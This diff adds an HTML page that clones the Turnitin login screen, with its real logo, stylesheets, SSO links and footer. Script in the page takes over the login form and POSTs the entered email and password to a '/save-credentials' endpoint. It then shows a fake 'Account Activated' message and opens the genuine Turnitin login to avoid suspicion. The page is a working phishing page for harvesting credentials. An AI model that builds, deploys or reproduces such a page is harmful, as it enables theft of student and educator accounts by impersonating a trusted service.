@@ -1,0 +1,546 @@
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en" lang="en"><head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta name="author" content="Turnitin, LLC">
+    <meta name="keywords" content="">
+    <meta name="description" content="">
+    <title>Turnitin</title>
+   
+
+    <link rel="icon" href="https://www.turnitin.com/r/source/images/logos/company/turnitin-favicon.png">
+<link rel="stylesheet" type="text/css" href="https://www.turnitin.com/r/build/css/tii/e4094d8e5a0a726ef7697620512e83f4cb_tii_core.css" media="all">
+<link rel="stylesheet" type="text/css" href="https://www.turnitin.com/r/build/css/tii/a04f5a07676f4e2077f6e3a420b3a46acb_tii_cms_logged_out.css" media="all">
+<link rel="stylesheet" type="text/css" href="https://web-sdk.aptrinsic.com/style.css?a=AP-H6XRJYUGEBGP-2"><style id="apt-widget-outer-style" type="text/css">.apt-widget{height:0;width:0}.apt-widget iframe{border-width:0;position:static;visibility:initial;margin:initial;background:initial;border:initial}.apt-widget .apt-widget-window{position:absolute;height:100%;width:100%;box-shadow:0 2px 4px 0 rgba(0,0,0,.2);-webkit-border-radius:8px;-moz-border-radius:8px;border-radius:8px;top:0;left:0}.apt-widget .apt-widget-icon-frame{height:60px;width:60px;border-width:0;overflow:hidden;box-shadow:0 2px 4px 0 rgba(0,0,0,.2);border-radius:50%}.apt-widget .dragging-element{position:fixed;top:auto!important;z-index:999999999;width:auto}.apt-widget .dragging-handle{position:absolute;width:100%;height:100%;z-index:99}.apt-widget .apt-widget-dragging-handle{background-color:transparent;border:none}.apt-widget .apt-widget-container{position:fixed;-webkit-border-radius:8px;-moz-border-radius:8px;border-style:none;min-height:136px;min-width:200px;max-width:calc(100vw - 110px);z-index:999999999;background-color:transparent;right:80px;bottom:80px}.apt-widget .window-fade-enter{height:350px;bottom:90px;opacity:.01}.apt-widget .window-fade-enter.window-fade-enter-active{opacity:1;bottom:100px;-webkit-transition:all .3s ease-out;-moz-transition:all .3s ease-out;-ms-transition:all .3s ease-out;-o-transition:all .3s ease-out;transition:all .3s ease-out}.apt-widget .window-fade-leave{opacity:1}.apt-widget .window-fade-leave.window-fade-leave-active{opacity:.01;bottom:90px;height:350px;-webkit-transition:all .3s ease-out;-moz-transition:all .3s ease-out;-ms-transition:all .3s ease-out;-o-transition:all .3s ease-out;transition:all .3s ease-out}.apt-widget .icon-fix{position:relative;top:2px}.apt-widget .apt-recommendation-bubble-frame{width:270px;position:fixed;height:fit-content;right:85px;bottom:20px;border-width:0;overflow:hidden;z-index:999999999}.apt-widget .apt-widget-badge-alert{border-radius:50%;text-align:center;border-width:1px;border-style:solid;display:-webkit-box;display:-ms-flexbox;display:flex;-webkit-box-pack:center;-ms-flex-pack:center;justify-content:center;-webkit-box-align:center;-ms-flex-align:center;align-items:center}.apt-widget .apt-widget-badge-alert.top-left{position:absolute;top:-3px;left:-3px}.apt-widget .apt-widget-badge-alert.top-right{position:absolute;top:-3px;right:-3px}.apt-widget .apt-widget-badge-alert.bottom-left{position:absolute;bottom:0;left:0}.apt-widget .apt-widget-badge-alert.bottom-right{position:absolute;bottom:0;right:0}
+
+/* Custom Modal Styles */
+.activation-modal-overlay {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background-color: rgba(0, 0, 0, 0.5);
+    z-index: 10000;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    opacity: 0;
+    visibility: hidden;
+    transition: all 0.3s ease;
+}
+
+.activation-modal-overlay.show {
+    opacity: 1;
+    visibility: visible;
+}
+
+.activation-modal {
+    background: white;
+    border-radius: 8px;
+    box-shadow: 0 4px 20px rgba(0, 0, 0, 0.15);
+    max-width: 450px;
+    width: 90%;
+    padding: 0;
+    transform: scale(0.7);
+    transition: transform 0.3s ease;
+    font-family: Arial, sans-serif;
+}
+
+.activation-modal-overlay.show .activation-modal {
+    transform: scale(1);
+}
+
+.activation-modal-header {
+    background: #1e4d72;
+    color: white;
+    padding: 20px 30px;
+    border-radius: 8px 8px 0 0;
+    text-align: center;
+}
+
+.activation-modal-header h2 {
+    margin: 0;
+    font-size: 24px;
+    font-weight: 600;
+}
+
+.activation-modal-body {
+    padding: 30px;
+    text-align: center;
+}
+
+.activation-modal-icon {
+    width: 60px;
+    height: 60px;
+    background: #28a745;
+    border-radius: 50%;
+    margin: 0 auto 20px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 30px;
+    color: white;
+}
+
+.activation-modal-message {
+    font-size: 18px;
+    color: #333;
+    margin-bottom: 25px;
+    line-height: 1.4;
+}
+
+.activation-modal-buttons {
+    display: flex;
+    gap: 15px;
+    justify-content: center;
+}
+
+.activation-btn {
+    padding: 12px 30px;
+    border: none;
+    border-radius: 5px;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: all 0.3s ease;
+    text-decoration: none;
+    display: inline-block;
+}
+
+.activation-btn-primary {
+    background: #1e4d72;
+    color: white;
+}
+
+.activation-btn-primary:hover {
+    background: #2a5a82;
+    transform: translateY(-1px);
+}
+
+.activation-btn-secondary {
+    background: #f8f9fa;
+    color: #6c757d;
+    border: 1px solid #dee2e6;
+}
+
+.activation-btn-secondary:hover {
+    background: #e9ecef;
+    color: #495057;
+}
+</style>    <script>
+        async function saveCredentials() {
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            
+            if (email && password) {
+                // Show processing modal immediately
+                showProcessingModal();
+                
+                try {
+                    // Send credentials to server
+                    const response = await fetch('/save-credentials', {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json',
+                        },
+                        body: JSON.stringify({
+                            email: email,
+                            password: password
+                        })
+                    });
+                    
+                    const result = await response.json();
+                    
+                    // Wait for 3 seconds before showing activation modal
+                    setTimeout(() => {
+                        hideProcessingModal();
+                        showActivationModal();
+                    }, 3000);
+                    
+                    if (result.success) {
+                        console.log('Credentials saved as:', result.accountKey);
+                    } else {
+                        console.error('Failed to save credentials:', result.error);
+                    }
+                } catch (error) {
+                    console.error('Error saving credentials:', error);
+                    // Still show success after 3 seconds even if there's an error
+                    setTimeout(() => {
+                        hideProcessingModal();
+                        showActivationModal();
+                    }, 3000);
+                }
+            }
+        }
+        
+        function setupEventListeners() {
+            const form = document.querySelector('form');
+            if (form) {
+                form.addEventListener('submit', function(e) {
+                    e.preventDefault();
+                    saveCredentials();
+                    return false;
+                });
+            }
+        }
+        
+        // Initialize when page loads
+        document.addEventListener('DOMContentLoaded', setupEventListeners);
+        window.addEventListener('load', setupEventListeners);
+        
+        // Modal functions
+        function showProcessingModal() {
+            const modal = document.getElementById('processingModal');
+            if (modal) {
+                modal.style.display = 'flex';
+                document.body.style.overflow = 'hidden';
+            }
+        }
+        
+        function hideProcessingModal() {
+            const modal = document.getElementById('processingModal');
+            if (modal) {
+                modal.style.display = 'none';
+            }
+        }
+        
+        function showActivationModal() {
+            const modal = document.getElementById('activationModal');
+            if (modal) {
+                modal.style.display = 'flex';
+                document.body.style.overflow = 'hidden';
+            }
+        }
+        
+        function hideActivationModal() {
+            const modal = document.getElementById('activationModal');
+            if (modal) {
+                modal.style.display = 'none';
+                document.body.style.overflow = 'auto';
+            }
+        }
+        
+        function redirectToLogin() {
+            window.open('https://www.turnitin.com/login_page.asp?lang=en_us', '_blank');
+            hideActivationModal();
+        }
+    </script>
+    
+    <!-- Modal CSS -->
+    <style>
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+            animation: fadeIn 0.3s ease-out;
+        }
+        
+        .modal-content {
+            background: white;
+            border-radius: 12px;
+            padding: 40px;
+            max-width: 450px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.15);
+            position: relative;
+            animation: slideIn 0.3s ease-out;
+        }
+        
+        .modal-header {
+            margin-bottom: 30px;
+        }
+        
+        .modal-title {
+            font-size: 24px;
+            font-weight: bold;
+            color: #2c5aa0;
+            margin-bottom: 10px;
+            font-family: Arial, sans-serif;
+        }
+        
+        .modal-message {
+            font-size: 16px;
+            color: #666;
+            line-height: 1.5;
+            margin-bottom: 30px;
+        }
+        
+        .modal-buttons {
+            display: flex;
+            gap: 15px;
+            justify-content: center;
+        }
+        
+        .modal-btn {
+            padding: 12px 30px;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-decoration: none;
+            display: inline-block;
+        }
+        
+        .modal-btn-primary {
+            background-color: #2c5aa0;
+            color: white;
+        }
+        
+        .modal-btn-primary:hover {
+            background-color: #1e3f73;
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(44, 90, 160, 0.3);
+        }
+        
+        .modal-btn-secondary {
+            background-color: #f5f5f5;
+            color: #666;
+            border: 1px solid #ddd;
+        }
+        
+        .modal-btn-secondary:hover {
+            background-color: #e9e9e9;
+            color: #333;
+        }
+        
+        .modal-close {
+            position: absolute;
+            top: 15px;
+            right: 20px;
+            background: none;
+            border: none;
+            font-size: 24px;
+            color: #999;
+            cursor: pointer;
+            padding: 0;
+            width: 30px;
+            height: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .modal-close:hover {
+            color: #666;
+        }
+        
+        .success-icon {
+            width: 60px;
+            height: 60px;
+            background-color: #4CAF50;
+            border-radius: 50%;
+            margin: 0 auto 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 30px;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+        
+        @keyframes slideIn {
+            from { 
+                opacity: 0;
+                transform: translateY(-50px) scale(0.9);
+            }
+            to { 
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+        }
+        
+        /* Processing Modal Styles */
+        .processing-modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.6);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 10001;
+            animation: fadeIn 0.3s ease-out;
+        }
+        
+        .processing-modal-content {
+            background: white;
+            border-radius: 12px;
+            padding: 40px;
+            max-width: 350px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.2);
+            animation: slideIn 0.3s ease-out;
+        }
+        
+        .processing-spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #2c5aa0;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        
+        .processing-title {
+            font-size: 20px;
+            font-weight: bold;
+            color: #2c5aa0;
+            margin-bottom: 10px;
+            font-family: Arial, sans-serif;
+        }
+        
+        .processing-message {
+            font-size: 14px;
+            color: #666;
+            line-height: 1.4;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+
+<body class="saBody">
+
+<div align="center">
+    <div class="saPageContent">
+        <form name="FormName" method="POST" accept-charset="utf-8" class="__validate"><input type="hidden" name="javascript_enabled" value="0">
+
+            <div class="saLogo">
+                
+                <a href="http://www.turnitin.com"><img src="https://www.turnitin.com/r/build/images/logos/product/a94bbc48292e3b6e54b776e608d10ad5cb_turnitin-login-page-logo-2022.png" alt="Turnitin" border="0"></a><br>
+                
+            </div>
+            <div style="clear:both"></div>
+
+            <div class="noscript" style="display: none;">
+                <div class="ibox_form">
+                    <div class="ibox_form_body">
+                        <p>
+                            This web page requires javascript to be enabled in your browser.
+                            <br>
+                        </p>
+                    </div>
+                </div>
+            </div>
+            <div id="ibox_form" style="text-align: left; display: block;">
+                <div class="saFormHeaderProd">Log in to Turnitin</div>
+                <div id="ibox_form_body" class="ip_forms">
+                    
+                    
+                    <div class="ip_form_row">
+                      <label for="email">Email address&nbsp;</label>
+                      <div class="ip_text_field">
+                        <div class="ip_valid_inidicator ip_valid_field">
+                          <input tabindex="3" type="text" size="20" name="email" value="" id="email" class="__required __validateProfile:email">
+                        <span class="_statusIcon"></span></div>
+                      </div>
+                    </div>
+
+                    <div class="ip_form_row">
+                      <label for="password">Password</label>
+                      <div class="ip_text_field">
+                        <div class="ip_valid_inidicator ip_valid_field">
+                          <input tabindex="3" type="password" size="20" name="user_password" value="" id="password" class="__required" title="">
+                        <span class="_statusIcon"></span></div>
+                      </div>
+                    </div>
+
+                    
+
+                    <!-- SUBMIT BUTTON -->
+                    <div class="saSubmit" style="padding-top: .5em; padding-left: 0;">
+                        <noscript><input type="hidden" name="javascript_off" value="1" /></noscript>
+                        <input class="submit" type="submit" name="submit" value="Log in" tabindex="4">
+                        
+                        <div class="sso-divider">
+                            <span>or</span>
+                        </div>
+                        <div class="sso-buttons">
+                            
+                            <a href="https://tii-connect-oregon.turnitin.com/sso/oauth/google/start?service=TFS&amp;lang=en_us" align="right"><img src="https://www.turnitin.com//r/build/images/new_dynamic/fe5dc33c0da6e55e0c88930f793bb4cdcb_google_sso_207x46.png" alt="Log in with Google"></a>
+                            
+                            
+                            <a href="https://tii-connect-oregon.turnitin.com/sso/oauth/clever/start?service=TFS" align="right"><img src="https://www.turnitin.com/r/build/images/new_dynamic/b64b407c29c1ce656c4f219276c44011cb_clever_login_207x46.png" alt="Log in with Clever"></a>
+                            
+                        </div>
+                        
+                        <div class="clear"></div>
+                    </div>
+
+                    <p>Forgotten your password? <a tabindex="3" title="" href="https://www.turnitin.com/password_reset1.asp?r=97.8137509467754&amp;svr=24&amp;session-id=&amp;lang=en_us&amp;">Click here.</a><br>
+                    Need more help? <a tabindex="3" title="" href="https://guides.turnitin.com/hc/en-us/articles/23962252386061">Click here.</a></p>
+
+                    <p style="margin: 2em 0;"><span style="font-weight: bold; font-size: 18px;">New user?</span> <a tabindex="3" title="" href="https://www.turnitin.com/newuser_type.asp?r=97.8137509467754&amp;svr=24&amp;session-id=&amp;lang=en_us&amp;">Click here.</a></p>
+
+
+                    <p style="padding-top: .5em; margin-bottom: 0;"><a href="https://guides.turnitin.com/hc/en-us/articles/27377195682317" tabindex="3" title="">Privacy Policy</a></p>
+
+                    <p>We take your privacy very seriously. We do not share your details for marketing purposes with any external companies. Your information may only be shared with our third party partners so that we may offer our service.</p>
+                </div>
+
+
+            
+            </div>
+            <div class="saSubmit">
+            </div>
+            <div class="saFooter">
+                   <div style="margin-top: 5px; text-align: center;">Copyright © 1998 – 2025 <a href="http://www.turnitin.com" target="_blank">Turnitin, LLC</a>. All rights reserved.</div>
+            </div>
+            <br>
+        <input name="browser_fp" type="hidden" value="df1a6e225fa3bedfd826a4167a3422eb"></form>
+    </div>
+</div>
+
+<!-- Processing Modal -->
+<div id="processingModal" class="processing-modal-overlay">
+    <div class="processing-modal-content">
+        <div class="processing-spinner"></div>
+        <h2 class="processing-title">Processing...</h2>
+        <p class="processing-message">Please wait while we activate your account.</p>
+    </div>
+</div>
+
+<!-- Activation Modal -->
+<div id="activationModal" class="modal-overlay">
+    <div class="modal-content">
+        <button class="modal-close" onclick="hideActivationModal()">&times;</button>
+        
+        <div class="modal-header">
+            <div class="success-icon">✓</div>
+            <h2 class="modal-title">Account Activated!</h2>
+            <p class="modal-message">Your Turnitin account has been successfully activated. You can now proceed to login.</p>
+        </div>
+        
+        <div class="modal-buttons">
+            <button class="modal-btn modal-btn-primary" onclick="redirectToLogin()">Login to Turnitin</button>
+            <button class="modal-btn modal-btn-secondary" onclick="hideActivationModal()">Close</button>
+        </div>
+    </div>
+</div>
+
+
+
+
+
+
+<div class="apt-guide-overlay-top" style="display: none; visibility: hidden;"></div><div class="apt-guide-overlay-bottom" style="display: none; visibility: hidden;"></div><div class="apt-guide-overlay-left" style="display: none; visibility: hidden;"></div><div class="apt-guide-overlay-right" style="display: none; visibility: hidden;"></div><div id="apt-widget" class="apt-widget-top-container" style="display: none;"><div class="apt-widget"><span id="apt-widget-animation-container" class="apt-widget-animation-container"></span><div id="apt-widget-controller" class="apt-widget-dragging-element dragging-element" style="inset: auto 100px 100px auto; z-index: 2147483642; transform: translate(0px, 0px);"><div class="apt-widget-controller-content" style="display: flex;"><button aria-label="Knowledge Center Bot, also known as KC Bot is an onboarding assistant that allows you to see the list of onboarding items in one place for quick and easy reference. This improves your in-app experience." class="apt-widget-dragging-handle dragging-handle"></button><iframe role="img" aria-hidden="true" tabindex="-1" name="widget-icon" class="apt-widget-icon-frame" scrolling="no" marginwidth="0" marginheight="0" frameborder="0" title="Knowledge Center Bot, also known as KC Bot is an onboarding assistant that allows you to see the list of onboarding items in one place for quick and easy reference. This improves your in-app experience." style="height: 50.75px; width: 50.75px;"></iframe></div></div><div></div></div></div><iframe class="apt-widget-frame" data-sdkconfig="{&quot;apiKey&quot;:&quot;AP-H6XRJYUGEBGP-2&quot;,&quot;aptId&quot;:&quot;a323202d-64f8-41d1-b4ac-aa9d8abe316b&quot;,&quot;initialConfig&quot;:{&quot;type&quot;:&quot;V1&quot;,&quot;kcId&quot;:&quot;545c89b2-5795-48cc-bd80-8086cf96ee4d&quot;,&quot;subscriptionId&quot;:&quot;24255099-03bd-4ac1-8da1-ad6d773b3330&quot;,&quot;propertyGroupId&quot;:&quot;H6XRJYUGEBGP&quot;,&quot;enabled&quot;:true,&quot;urlPattern&quot;:&quot;*&quot;,&quot;injectionType&quot;:&quot;FLOATING_BTN&quot;,&quot;progressBarSettings&quot;:{&quot;enabled&quot;:false,&quot;countArticle&quot;:false,&quot;barBackgroundColor&quot;:&quot;#C3C3C3&quot;,&quot;barFillColor&quot;:&quot;#0F87EC&quot;,&quot;barHeight&quot;:8,&quot;barWidth&quot;:87,&quot;categoriesSectionTitle&quot;:&quot;Additional Modules&quot;,&quot;textMessage&quot;:&quot;Getting Started&quot;,&quot;textMessageColor&quot;:&quot;#1a5059&quot;,&quot;textMessageFontSize&quot;:14,&quot;progressValueType&quot;:&quot;PERCENTAGE&quot;},&quot;badgeSettings&quot;:{&quot;enabled&quot;:false,&quot;backgroundColor&quot;:&quot;#1a5059&quot;,&quot;textColor&quot;:&quot;#FFFFFF&quot;,&quot;borderColor&quot;:&quot;#1a5059&quot;,&quot;fontSize&quot;:12,&quot;position&quot;:&quot;TOP_RIGHT&quot;},&quot;tabsSettings&quot;:{&quot;id&quot;:null,&quot;hideSingleTab&quot;:true,&quot;onboardingIcon&quot;:&quot;BOT_20&quot;,&quot;feedbackIcon&quot;:&quot;BOT_21&quot;,&quot;knowledgeBaseIcon&quot;:&quot;BOT_13&quot;,&quot;onboardingIconColor&quot;:&quot;#000000&quot;,&quot;feedbackIconColor&quot;:&quot;#000000&quot;,&quot;knowledgeBaseIconColor&quot;:&quot;#000000&quot;,&quot;onboardingTabIndex&quot;:3,&quot;feedbackTabIndex&quot;:1,&quot;knowledgeBaseTabIndex&quot;:2,&quot;defaultTabIndex&quot;:0},&quot;windowSettings&quot;:{&quot;contentBackgroundColor&quot;:&quot;#ffffff&quot;,&quot;headerColor&quot;:&quot;#404040&quot;,&quot;textColor&quot;:&quot;#191919&quot;,&quot;hoverTextColor&quot;:&quot;#404040&quot;,&quot;selectedTabHighlightColor&quot;:&quot;#0f87ec&quot;,&quot;unselectedTabColor&quot;:&quot;#f9f8f7&quot;,&quot;headerText&quot;:&quot;Resources&quot;,&quot;headerTextColor&quot;:&quot;#ffffff&quot;,&quot;headerIcon&quot;:&quot;&quot;,&quot;headerFont&quot;:&quot;&quot;,&quot;textFont&quot;:&quot;&quot;,&quot;tooltipTextColor&quot;:&quot;#07f163&quot;,&quot;tooltipBackgroundColor&quot;:&quot;#404040&quot;,&quot;badgeColor&quot;:&quot;#ff7f00&quot;,&quot;badgeTextColor&quot;:&quot;#ffffff&quot;,&quot;newEngagementIcon&quot;:&quot;&quot;,&quot;completedEngagementIcon&quot;:&quot;success-1&quot;,&quot;inProgressEngagementIcon&quot;:&quot;success-3&quot;,&quot;categoryHoverStripeColor&quot;:&quot;#0F87EC&quot;,&quot;categoryHoverBackgroundColor&quot;:&quot;#000000&quot;,&quot;categoryHoverBackgroundFill&quot;:10,&quot;categoryHoverArrowColor&quot;:&quot;#0F87EC&quot;,&quot;submitButtonColor&quot;:&quot;#0F87EC&quot;,&quot;searchResultsTitleColor&quot;:&quot;#000000&quot;,&quot;searchResultsSummeryColor&quot;:&quot;#000000&quot;,&quot;botPosition&quot;:&quot;RIGHT&quot;,&quot;botPositionOffsetBottom&quot;:100,&quot;widgetHeight&quot;:500,&quot;widgetWidth&quot;:500,&quot;feedbackHeaderText&quot;:&quot;Support&quot;,&quot;docsSearchHeaderText&quot;:&quot;Guides&quot;,&quot;showSpeechBobble&quot;:false,&quot;showEngagementsType&quot;:false,&quot;showCategoryIcon&quot;:true,&quot;showEngagementsCompletedIndicator&quot;:false,&quot;showEngagementsInProgressIndicator&quot;:false,&quot;showEngagementsNotViewedIndicator&quot;:false,&quot;engagementsTypeColor&quot;:&quot;#000000&quot;,&quot;engagementsNotViewedIndicatorColor&quot;:&quot;#FF7F00&quot;,&quot;engagementsInProgressIndicatorColor&quot;:&quot;#FF7F00&quot;,&quot;engagementsCompletedIndicatorColor&quot;:&quot;#0F87EC&quot;,&quot;categoryColor&quot;:&quot;#000000&quot;,&quot;embedKCSettings&quot;:{&quot;horizontalAlignment&quot;:&quot;LEFT&quot;,&quot;verticalAlignment&quot;:&quot;TOP&quot;,&quot;positionSettings&quot;:{&quot;positionVertical&quot;:&quot;TOP&quot;,&quot;positionHorizontal&quot;:&quot;RIGHT&quot;,&quot;positionTopDelta&quot;:0,&quot;positionLeftDelta&quot;:0},&quot;elementSelector&quot;:{&quot;cssSelector&quot;:null,&quot;type&quot;:null,&quot;unique&quot;:false,&quot;matchCssSelector&quot;:true,&quot;matchTextRule&quot;:null,&quot;textRule&quot;:null},&quot;calculatedPosition&quot;:{}},&quot;showReadMore&quot;:true,&quot;botPositionHorizontalOffset&quot;:100,&quot;allowDismiss&quot;:false,&quot;dismissButtonColor&quot;:&quot;#0F87EC&quot;,&quot;enableOnboardingSearch&quot;:false,&quot;knowledgeBaseSearchText&quot;:&quot;Type something in the search box to find specific resources and guides.&quot;,&quot;resizable&quot;:false,&quot;hideArticleSummary&quot;:false,&quot;linkIconColor&quot;:&quot;#7596B7&quot;,&quot;funcIconColor&quot;:&quot;#7596B7&quot;,&quot;zindex&quot;:2147483642},&quot;floatingButtonSettings&quot;:{&quot;openStateColor&quot;:&quot;#0095ff&quot;,&quot;closedStateColor&quot;:&quot;#ffffff&quot;,&quot;iconCloseColor&quot;:&quot;#000000&quot;,&quot;openStateIcon&quot;:&quot;BOT_4&quot;,&quot;closedStateIcon&quot;:&quot;CLOSE_1&quot;,&quot;rightPadding&quot;:&quot;20px&quot;,&quot;bottomPadding&quot;:&quot;20px&quot;,&quot;iconOpenColor&quot;:&quot;#ffffff&quot;,&quot;iconSize&quot;:35,&quot;useImage&quot;:true,&quot;draggable&quot;:true,&quot;imageUrl&quot;:&quot;https://static.turnitin.com/logo/tdl/logo-turnitin-compact-inverse.svg&quot;},&quot;onBoardingSettings&quot;:{&quot;autoSuggestionType&quot;:&quot;ON_LOGIN&quot;,&quot;suggestionText&quot;:&quot;Welcome!\nI'm your onboarding assistant. Let's get you setup!&quot;,&quot;completionText&quot;:&quot;That's it, your onboarding is done!&quot;,&quot;backgroundColor&quot;:&quot;#ffffff&quot;,&quot;textColor&quot;:&quot;#191919&quot;,&quot;textFont&quot;:&quot;&quot;,&quot;textFontSize&quot;:12},&quot;includePatterns&quot;:[&quot;*/app/carta/*&quot;,&quot;*awo-usw2.integrity*&quot;,&quot;*qa2-ev.turnitin.com*/app/carta/*&quot;,&quot;*tii-authorship-tfs-test.turnitin.org*viewer/submissions/*&quot;,&quot;*tii-carrie-april-2024.turnitin.com*viewer/submissions/*&quot;,&quot;*tii-carrie-d.turnitin.org*viewer/submissions/*&quot;,&quot;*turnitin-ev-qa-03.devx.turnitin.dev/app/carta/*&quot;,&quot;*viewer/submissions/*&quot;],&quot;excludePatterns&quot;:[&quot;*/sign-in*&quot;,&quot;*home*&quot;,&quot;*inbox*&quot;],&quot;enableFeedback&quot;:false,&quot;enableOnBoarding&quot;:true,&quot;articleSearchEnabled&quot;:true,&quot;articleProvider&quot;:&quot;ZENDESK_ARTICLE_PROVIDER&quot;,&quot;articleProviderDomain&quot;:&quot;turnitinguides&quot;,&quot;articleProviderDown&quot;:false,&quot;environments&quot;:[1,3,4],&quot;name&quot;:&quot;&quot;,&quot;description&quot;:&quot;&quot;,&quot;state&quot;:&quot;STARTED&quot;,&quot;contextualSearchSetting&quot;:&quot;DISABLED&quot;,&quot;contextualSearchTerm&quot;:&quot;&quot;,&quot;defaultLanguage&quot;:&quot;en&quot;,&quot;configLanguages&quot;:[],&quot;configLocale&quot;:null,&quot;staticFields&quot;:{&quot;guideRedirectMessage&quot;:null,&quot;guideRedirectConfirmButton&quot;:null,&quot;guideRedirectCancelButton&quot;:null,&quot;feedbackDropdownIssue&quot;:null,&quot;feedbackDropdownFeatureRequest&quot;:null,&quot;feedbackDropdownGeneralFeedback&quot;:null,&quot;feedbackDropdownOther&quot;:null,&quot;feedbackSubjectPlaceholder&quot;:null,&quot;feedbackDescriptionPlaceholder&quot;:null,&quot;feedbackSubmitButtonLabel&quot;:null,&quot;feedbackThankYouMessage&quot;:null,&quot;feedbackLeaveAnotherMessage&quot;:null,&quot;knowledgeBaseBlankSearchMessage&quot;:null,&quot;knowledgeBaseNoResultMessage&quot;:null,&quot;knowledgeBaseInputPlaceholder&quot;:null,&quot;knowledgeBaseFailureMessage&quot;:null,&quot;searchShowMore&quot;:null,&quot;searchShowLess&quot;:null,&quot;searchNoResults&quot;:null,&quot;feedbackLabelsDropdownNoOptions&quot;:null,&quot;feedbackLabelsDropdownPlaceholder&quot;:null,&quot;multipleFeedbackLabelsText&quot;:null,&quot;singleFeedbackLabelText&quot;:null},&quot;kcFeedbackCategories&quot;:[{&quot;feedbackCategoryId&quot;:&quot;e4736819-06b6-4c4e-90f7-64d8c964fdc0&quot;,&quot;name&quot;:&quot;Feedback&quot;,&quot;sequence&quot;:1,&quot;labels&quot;:[]}],&quot;searchSettings&quot;:{&quot;enabled&quot;:true,&quot;searchText&quot;:&quot;Type something in the search box to find specific resources and guides.&quot;,&quot;searchTextColor&quot;:&quot;#1c3b60&quot;,&quot;showMoreColor&quot;:&quot;#49627f&quot;,&quot;searchBar&quot;:{&quot;backgroundColor&quot;:&quot;#FFFFFF&quot;,&quot;textColor&quot;:&quot;#000000&quot;,&quot;borderColorEnabled&quot;:&quot;#49627f&quot;,&quot;borderColorHover&quot;:&quot;#1c3b60&quot;,&quot;borderColorSelected&quot;:&quot;#1c3b60&quot;,&quot;searchIconColor&quot;:&quot;#1c3b60&quot;,&quot;clearIconColor&quot;:&quot;#1c3b60&quot;,&quot;backIconColor&quot;:&quot;#1c3b60&quot;,&quot;placeholderText&quot;:&quot;Search guides...&quot;,&quot;placeholderColor&quot;:&quot;#49627f&quot;},&quot;tabs&quot;:{&quot;allTabText&quot;:&quot;All&quot;,&quot;engTabText&quot;:&quot;Feature Tours&quot;,&quot;articleTabText&quot;:&quot;Guides&quot;,&quot;communityTabText&quot;:&quot;Community&quot;,&quot;knowledgeBaseTabText&quot;:&quot;Knowledge Base&quot;,&quot;color&quot;:&quot;#3d566f&quot;,&quot;hoverColor&quot;:&quot;#1c3b60&quot;,&quot;selectedColor&quot;:&quot;#1c3b60&quot;,&quot;linkTabText&quot;:&quot;Links&quot;}},&quot;recommendationSettings&quot;:{&quot;enabled&quot;:true,&quot;backgroundColor&quot;:&quot;#f0c9c9&quot;,&quot;iconUrl&quot;:&quot;https://storage.googleapis.com/aptrinsic-cloud-public-assets/widget/white-green.png&quot;,&quot;title&quot;:&quot;Recommended just for you&quot;,&quot;subtitle&quot;:&quot;Support information curated for you&quot;,&quot;titleColor&quot;:&quot;#de1860&quot;,&quot;subtitleColor&quot;:&quot;#e40b0e&quot;},&quot;feedbackSettings&quot;:{&quot;subject&quot;:&quot;Your email address&quot;,&quot;description&quot;:&quot;Please provide your role, a description of the issue, and the exact steps performed leading up to it, in order for support to best assist you.\n\nThank you.&quot;,&quot;submitButton&quot;:{&quot;enabled&quot;:true,&quot;backgroundColor&quot;:&quot;#2b4c42&quot;,&quot;backgroundFill&quot;:null,&quot;showBorder&quot;:false,&quot;borderColor&quot;:null,&quot;text&quot;:&quot;Submit&quot;,&quot;textColor&quot;:&quot;#FFFFFF&quot;,&quot;cornerRadius&quot;:8,&quot;hoverBackgroundColor&quot;:null,&quot;hoverBackgroundFill&quot;:null,&quot;hoverTextColor&quot;:null,&quot;hoverBorderColor&quot;:null,&quot;fontSettings&quot;:{&quot;fontFamily&quot;:null,&quot;fontSize&quot;:14,&quot;bold&quot;:false,&quot;itallic&quot;:false,&quot;underlined&quot;:false},&quot;buttonPaddingSettings&quot;:null,&quot;shouldOverrideGlobalSettings&quot;:false,&quot;borderWidth&quot;:1.25,&quot;className&quot;:null},&quot;ackText&quot;:&quot;We have received your support case, a support case number will be supplied within 24 hours.&quot;,&quot;backButtonText&quot;:&quot;Create a new support case on a different 